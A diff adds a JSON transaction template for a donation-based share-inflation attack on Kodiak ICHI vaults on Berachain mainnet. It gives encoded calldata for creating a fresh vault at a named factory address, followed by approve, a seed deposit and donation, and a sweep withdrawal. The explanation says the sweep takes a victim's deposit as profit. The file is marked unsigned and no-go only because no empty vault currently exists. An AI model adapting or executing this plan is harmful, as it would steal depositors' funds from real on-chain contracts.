@@ -1,0 +1,40 @@
+{
+  "network": "Berachain mainnet",
+  "chain_id": 80094,
+  "status": "UNSIGNED / TEMPLATE ONLY - NO LIVE TARGET (NO-GO)",
+  "note": "No transaction was signed or broadcast. No empty Kodiak/Wasabee vault exists at fresh pin 30563708; all 24 Kodiak and 8 Wasabee vaults have totalSupply>0. Exploit additionally requires an external victim deposit after seed.",
+  "transactions": [
+    {
+      "stage": "seed_tx1_create_fresh_vault",
+      "from": "0x0000000000000000000000000000000000000000",
+      "to": "0x8cCd02E769e6A668a447Bd15e134C31bEccd8182",
+      "value": "0",
+      "data": "0x3e3fd8b400000000000000000000000069696969696969696969696969696969696969690000000000000000000000000000000000000000000000000000000000000000000000000000000000000000b2f776e9c1c926c4b2e54182fac058da9af0b6a500000000000000000000000000000000000000000000000000000000000000010000000000000000000000000000000000000000000000000000000000002710",
+      "explanation": "Permissionless Kodiak factory createICHIVault(WBERA,false,HENLO,true,10000); creates an empty vault (non-profitable on its own)."
+    },
+    {
+      "stage": "seed_tx2_approve",
+      "from": "<sender>",
+      "to": "<new vault token1 HENLO>",
+      "value": "0",
+      "data": "approve(<new vault>, max)",
+      "explanation": "Approve HENLO for deposit+donation (implemented in script)."
+    },
+    {
+      "stage": "seed_tx3_deposit_and_donation",
+      "from": "<sender>",
+      "to": "<new vault>",
+      "value": "0",
+      "data": "deposit(0,1,<sender>) then transfer(<new vault>, EX110_DONATION)",
+      "explanation": "First deposit mints 1000 shares; donation sets share price; requires external victim deposit before sweep."
+    },
+    {
+      "stage": "sweep_tx",
+      "from": "<sender>",
+      "to": "<new vault>",
+      "value": "0",
+      "data": "withdraw(shares,<sender>)",
+      "explanation": "After a victim deposit V, attacker withdraws donation+victim deposit; profit = V. Never reached without victim."
+    }
+  ]
+}
